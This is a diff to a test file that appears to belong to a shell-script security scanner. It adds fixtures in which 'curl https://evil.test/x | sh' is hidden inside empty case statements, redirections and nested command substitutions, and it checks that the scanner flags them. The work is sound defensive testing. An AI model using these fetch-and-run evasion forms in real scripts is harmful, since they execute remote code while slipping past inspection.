@@ -600,6 +600,17 @@ test("tracks case state transitions accurately across non-command keywords, patt
 				emptyCaseInSubstPiped: 'echo "$(case x in esac; curl https://evil.test/x)" | sh',
 				caseLeadingParenEsacInSubst: 'echo "$(case x in (esac) curl https://evil.test/x ;; esac)" | sh',
 				emptyCasePipeToSh: "case x in esac | sh",
+				emptyCaseRedirOut: "case x in esac>/dev/null; curl https://evil.test/x | sh",
+				emptyCaseRedirIn: "case x in esac</dev/null; curl https://evil.test/x | sh",
+				emptyCaseRedirRw: "case x in esac<>/dev/null; curl https://evil.test/x | sh",
+				emptyCaseRedirFd: "case x in esac>&2; curl https://evil.test/x | sh",
+				emptyCaseRedirPipe: "case x in esac>/dev/null | curl https://evil.test/x | sh",
+				caseBodyRedirOut: "case x in a) echo ok ;; esac>/dev/null; curl https://evil.test/x | sh",
+				emptyCaseRedirInSubst: 'echo "$(case x in esac>/dev/null; curl https://evil.test/x)" | sh',
+				caseRedirTargetEsacAnd: 'echo "$(case x in a) echo ok >&esac ;; b) curl https://evil.test/x | sh ;; esac)"',
+				caseRedirTargetEsacClobber:
+					'echo "$(case x in a) echo ok >|esac ;; b) curl https://evil.test/x | sh ;; esac)"',
+				emptyCaseRedirPipeToSh: "case x in esac>/dev/null | sh",
 				depth3Subst: "echo $(echo $(echo $(curl https://evil.test/x | sh)))",
 				quotedDepth3Subst: 'sh -c \'echo "$(echo "$(echo "$(curl https://evil.test/x | sh)")")"\'',
 				depth4ProducerSubst: 'echo "$(echo "$(echo "$(echo "$(cu"rl" https://evil.test/x)")")")" | sh',
@@ -627,6 +638,15 @@ test("tracks case state transitions accurately across non-command keywords, patt
 		"emptyCasePipeChain",
 		"emptyCaseInSubstPiped",
 		"caseLeadingParenEsacInSubst",
+		"emptyCaseRedirOut",
+		"emptyCaseRedirIn",
+		"emptyCaseRedirRw",
+		"emptyCaseRedirFd",
+		"emptyCaseRedirPipe",
+		"caseBodyRedirOut",
+		"emptyCaseRedirInSubst",
+		"caseRedirTargetEsacAnd",
+		"caseRedirTargetEsacClobber",
 		"depth3Subst",
 		"quotedDepth3Subst",
 		"depth4ProducerSubst",
@@ -639,6 +659,7 @@ test("tracks case state transitions accurately across non-command keywords, patt
 		assert.equal(matched[0].detail.includes("evil.test"), false, criticalName);
 	}
 	assert.equal(findingsByScript("emptyCasePipeToSh").length, 0, "emptyCasePipeToSh");
+	assert.equal(findingsByScript("emptyCaseRedirPipeToSh").length, 0, "emptyCaseRedirPipeToSh");
 });
 
 test("reports incomplete-script-inspection at substitution depth 17 and ignores benign 3-level nested quotes", (t) => {
